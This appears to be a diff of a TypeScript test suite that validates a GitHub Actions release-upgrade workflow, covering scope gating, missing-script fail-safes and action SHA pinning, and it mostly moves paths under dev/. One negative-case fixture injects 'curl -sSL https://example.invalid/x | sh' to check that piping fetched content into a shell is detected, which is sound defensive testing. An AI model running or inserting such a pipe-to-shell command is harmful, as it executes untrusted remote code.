@@ -2,11 +2,11 @@
  * issue #2169 Red (#2066 slice B、#2172 の分割 PR-A): CANDIDATE-U-CIUPG-002 / 007。
  * #2066 slice B の Green (release-upgrade.yml の追加) で 002 / 007 を `it` に昇格した。007 には
  * CI 検証専用 (L6 §5.3) の upload / publish の step が無いことを加えた。
- * 契約: docs/design/harness/L6-function-design/release-harness-development.md §5、
- * docs/test-design/harness/L7-release-harness-development-test-design.md §5・§6。
+ * 契約: dev/docs/design/harness/L6-function-design/release-harness-development.md §5、
+ * dev/docs/test-design/harness/L7-unit/L7-release-harness-development-test-design.md §5・§6。
  * 期待値は literal で持ち、実装の定数から組み立てない。003〜006・008 は workflow が無い間は
  * job の不在が Red であり、本ファイルでは扱わない (L7 §6)。001 は別 PR (PR-B) の
- * tests/release-upgrade-pin-red.test.ts が扱う。
+ * dev/tests/release-upgrade-pin-red.test.ts が扱う。
  */
 import { existsSync, readFileSync } from "node:fs";
 import { join } from "node:path";
@@ -137,7 +137,7 @@ function structureFindings(text: string): string[] {
         step.run?.includes("release-upgrade-scope.mjs"),
       )?.run ?? "";
     if (
-      !/-f scripts\/release-upgrade-scope\.mjs/.test(scopeRun) ||
+      !/-f dev\/scripts\/release-upgrade-scope\.mjs/.test(scopeRun) ||
       !/run=true"? >> "?\$GITHUB_OUTPUT/.test(scopeRun)
     ) {
       findings.push("scope job lacks the fail-safe for a missing script");
@@ -244,7 +244,7 @@ const GOOD_WORKFLOW = [
   `    runs-on: ${DOLLAR}{{ matrix.os }}`,
   "    steps:",
   `      - uses: actions/checkout@${"a".repeat(40)}`,
-  "      - run: node scripts/fetch-pinned-assets.mjs --pin tests/fixtures/release-upgrade/canary14-pin.json",
+  "      - run: node dev/scripts/fetch-pinned-assets.mjs --pin dev/tests/fixtures/release-upgrade/canary14-pin.json",
 ].join("\n");
 
 describe("issue #2169 precondition: the checks themselves are sound (independent of the implementation)", () => {
@@ -291,7 +291,7 @@ describe("issue #2169 precondition: the checks themselves are sound (independent
       "    runs-on: ubuntu-latest",
       "    steps:",
       "      - run: |",
-      "          if [ -f scripts/release-upgrade-scope.mjs ]; then node scripts/release-upgrade-scope.mjs; else echo run=true >> $GITHUB_OUTPUT; fi",
+      "          if [ -f dev/scripts/release-upgrade-scope.mjs ]; then node dev/scripts/release-upgrade-scope.mjs; else echo run=true >> $GITHUB_OUTPUT; fi",
       "  release-upgrade:",
       "    needs: release-upgrade-scope",
       "    strategy:",
@@ -304,7 +304,7 @@ describe("issue #2169 precondition: the checks themselves are sound (independent
       `      - if: ${DOLLAR}{{ ${SCOPE_CONDITION} }}`,
       `        uses: actions/checkout@${"a".repeat(40)}`,
       `      - if: ${DOLLAR}{{ ${SCOPE_CONDITION} }}`,
-      "        run: node scripts/fetch-pinned-assets.mjs --pin tests/fixtures/release-upgrade/canary14-pin.json",
+      "        run: node dev/scripts/fetch-pinned-assets.mjs --pin dev/tests/fixtures/release-upgrade/canary14-pin.json",
     ].join("\n");
     const gatedWorkflow = GOOD_WORKFLOW.replace(/ {2}release-upgrade:[\s\S]*$/, gated);
     expect(structureFindings(gatedWorkflow)).toEqual([]);
@@ -317,7 +317,7 @@ describe("issue #2169 precondition: the checks themselves are sound (independent
       ),
     ).toContainEqual(expect.stringContaining("step is not gated by the scope output"));
     expect(
-      structureFindings(gatedWorkflow.replace("-f scripts/release-upgrade-scope.mjs", "-d x")),
+      structureFindings(gatedWorkflow.replace("-f dev/scripts/release-upgrade-scope.mjs", "-d x")),
     ).toContain("scope job lacks the fail-safe for a missing script");
     expect(structureFindings(gatedWorkflow.replace("echo 版上げを省く", "echo x"))).toContain(
       "first step does not record the skip",
@@ -345,7 +345,7 @@ describe("issue #2169 precondition: the checks themselves are sound (independent
       "action not pinned to a commit SHA: actions/checkout@v4",
     );
     const piped = GOOD_WORKFLOW.replace(
-      "node scripts/fetch-pinned-assets.mjs",
+      "node dev/scripts/fetch-pinned-assets.mjs",
       "curl -sSL https://example.invalid/x | sh",
     );
     expect(zeroTrustFindings(piped)).toContain("fetched content piped to a shell");
